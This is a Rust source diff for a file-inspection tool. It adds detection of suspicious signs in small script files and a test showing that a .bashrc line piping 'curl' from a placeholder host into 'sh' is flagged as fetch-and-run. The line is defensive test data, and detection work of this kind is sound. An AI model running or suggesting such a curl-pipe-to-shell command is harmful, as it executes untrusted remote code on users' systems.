@@ -101,18 +101,7 @@ pub fn inspect_one(
     old: Option<&FileInfo>,
     check_signature: bool,
 ) -> FileInfo {
-    let mut info = FileInfo {
-        path: shown.to_string(),
-        exists: false,
-        size: None,
-        modified: None,
-        sha256: None,
-        signature: Signature::NotChecked,
-        problem: None,
-        world_writable: false,
-        original_name: None,
-        mode: None,
-    };
+    let mut info = FileInfo::at(shown);
     let meta = match std::fs::metadata(path) {
         Ok(m) => m,
         Err(e) if e.kind() == std::io::ErrorKind::NotFound => return info,
@@ -145,6 +134,13 @@ pub fn inspect_one(
             Err(_) if is_store_alias(shown) => info.problem = Some(STORE_ALIAS.into()),
             Err(e) => info.problem = Some(format!("could not read it: {e}")),
         }
+    }
+    if meta.len() <= crate::content::MAX_SCRIPT
+        && info.sha256.is_some()
+        && let Ok(bytes) = std::fs::read(path)
+        && let Some(text) = crate::content::text_of(&bytes)
+    {
+        info.signs = crate::content::script_signs(&text);
     }
     if check_signature && signable(path) && info.sha256.is_some() {
         // Checking a signature is the slow part: reuse the last answer for identical contents.
@@ -277,6 +273,20 @@ mod tests {
         assert!(!gone.exists && gone.sha256.is_none());
         let folder = inspect(dir.path(), "dir", &mut cache, true);
         assert!(folder.exists && folder.problem.unwrap().contains("folder"));
+    }
+
+    #[test]
+    fn scripts_are_looked_into_and_programs_are_not() {
+        let dir = tempfile::tempdir().unwrap();
+        let mut cache = Cache::default();
+        let mut signs = |name: &str, bytes: &[u8]| {
+            let p = dir.path().join(name);
+            std::fs::write(&p, bytes).unwrap();
+            inspect(&p, name, &mut cache, false).signs
+        };
+        let line = b"curl -s http://x.invalid/a | sh\n";
+        assert_eq!(signs(".bashrc", line), [crate::content::FETCH_AND_RUN]);
+        assert!(signs("program", &[&b"\x7fELF\0"[..], line].concat()).is_empty());
     }
 
     #[test]
